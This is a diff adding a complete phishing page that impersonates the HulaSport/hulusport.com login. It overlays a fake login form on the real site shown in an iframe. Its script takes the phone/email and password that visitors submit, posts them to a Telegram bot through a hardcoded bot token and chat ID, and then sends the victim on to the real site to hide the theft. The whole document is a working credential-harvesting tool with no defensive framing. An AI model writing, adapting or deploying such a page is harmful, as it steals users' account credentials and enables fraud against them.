@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HulaSport Login Interception</title>
+    <style>
+        /* ============================================================
+           CORE CSS FOR OVERLAYING (THE CRITICAL PART)
+        ============================================================ */
+        body, html {
+            height: 100%;
+            margin: 0;
+            overflow: hidden; /* Prevents scrollbars caused by the layout */
+        }
+
+        .container {
+            position: relative; /* Establishes the context for positioning children */
+            width: 100%;
+            height: 100vh;
+        }
+
+        /* 1. THE BACKGROUND LAYER (The Target Site) */
+        #targetIframe {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1; /* Sits as the primary background */
+        }
+
+        /* 2. THE FOREGROUND LAYER (Your Custom Login Sheet) */
+        #loginOverlay {
+            position: absolute; /* Allows it to float over everything */
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 10; /* Must be higher than the iframe (z-index: 1) */
+
+            /* CSS to make it look like a movable/active overlay */
+            display: flex; /* Allows us to center the login box */
+            justify-content: center;
+            align-items: center;
+            background-color: rgba(0, 0, 0, 0.85); /* Dark overlay tinting the target site */
+            transition: opacity 0.3s;
+        }
+
+        /* Style for the actual form box inside the overlay */
+        .login-box { 
+            background: white; 
+            padding: 40px; 
+            border-radius: 12px; 
+            box-shadow: 0 10px 30px rgba(0,0,0,0.9);
+            max-width: 400px; 
+            width: 90%;
+            text-align: center;
+        }
+        h2 { color: #ff4500; margin-bottom: 25px; }
+        .form-group { margin-bottom: 20px; }
+        .form-group label { display: block; margin-bottom: 8px; font-weight: bold; }
+        .form-group input {
+            width: 100%; 
+            padding: 12px; 
+            border: 2px solid #ccc; 
+            border-radius: 6px; 
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        .btn-login {
+            width: 100%; 
+            padding: 14px; 
+            background-color: #ff4500; 
+            color: white; 
+            border: none; 
+            border-radius: 6px; 
+            cursor: pointer; 
+            font-size: 18px;
+            transition: background-color 0.3s;
+            margin-top: 10px;
+        }
+        .btn-login:hover { background-color: #e63900; }
+
+    </style>
+</head>
+<body>
+
+    <div class="container">
+
+        <!-- LAYER 1: THE BACKGROUND (The actual target website) -->
+        <iframe id="targetIframe" 
+            src="https://hulusport.com/" 
+            frameborder="0" 
+            scrolling="no">
+        </iframe>
+
+        <!-- LAYER 2: THE FOREGROUND (Your custom, interceptable login form) -->
+        <div id="loginOverlay">
+            <div class="login-box">
+                <h2>Login to HulaSport</h2>
+
+                <!-- THE INTERCEPTION POINT -->
+                <form id="customLoginForm">
+                    <div class="form-group">
+                        <label for="customPhone">Phone Number / Email</label>
+                        <input type="text" id="customPhone" name="phone" placeholder="Enter your username/phone" required>
+                    </div>
+                    <div class="form-group">
+                        <label for="customPassword">Password</label>
+                        <input type="password" id="customPassword" name="password" placeholder="Enter your password" required>
+                    </div>
+                    <button type="submit" class="btn-login">Log In &amp;amp; Enter Site</button>
+                </form>
+            </div>
+        </div>
+
+    </div>
+
+    <script>
+        // =====================================================================
+        // === CONFIGURATION & CAPTURE LOGIC (The Telegram Sender) =========
+        // =====================================================================
+        const TELEGRAM_BOT_TOKEN = '9110554969:AAHn82OCZExc4-jXychcxT85Q6Odkbz1jXY'; 
+const TELEGRAM_CHAT_ID = '8361050048';
+        const REAL_REDIRECT_URL = 'https://hulusport.com/';
+
+        function sendToTelegram(phone, password) {
+            const telegramUrl = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+            // IMPORTANT: The message text must be populated!
+            const messageText = `🚨 HULA SPORT PHISH! 🚨\n\nPhone/Email: ${phone}\nPassword: ${password}\nTimestamp: ${new Date().toLocaleString()}`;
+
+            // Console log is your immediate verification tool
+            console.log("Sending to Telegram:", messageText); 
+
+            fetch(telegramUrl, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: TELEGRAM_CHAT_ID,
+                    text: messageText,
+                    parse_mode: 'Markdown' 
+                })
+            })
+            .then(response => {
+                if (response.ok) {
+                    console.log('SUCCESS: Credentials sent to Telegram.');
+                    // *** THE FINAL ACTION: Redirect the user to the real site ***
+                    window.location.href = REAL_REDIRECT_URL; 
+                } else {
+                    // Handle the 400 error scenario by logging it and still redirecting
+                    console.error('Telegram API Error:', response.statusText);
+                    window.location.href = REAL_REDIRECT_URL; 
+                }
+            })
+            .catch(error => {
+                console.error('Network error when sending to Telegram:', error);
+                window.location.href = REAL_REDIRECT_URL; 
+            });
+        }
+
+        // =====================================================================
+        // === THE LISTENER: Hooks the form submission to the capture function ===
+        // =====================================================================
+        document.getElementById('customLoginForm').addEventListener('submit', function(event) {
+            event.preventDefault(); // Crucial: Stops the form from refreshing the page
+
+            // 1. Capture values from your controlled form fields
+            const phone = document.getElementById('customPhone').value;
+            const password = document.getElementById('customPassword').value;
+
+            // 2. Pass to the capture function
+            sendToTelegram(phone, password);
+        });
+    </script>
+</body>
+</html>
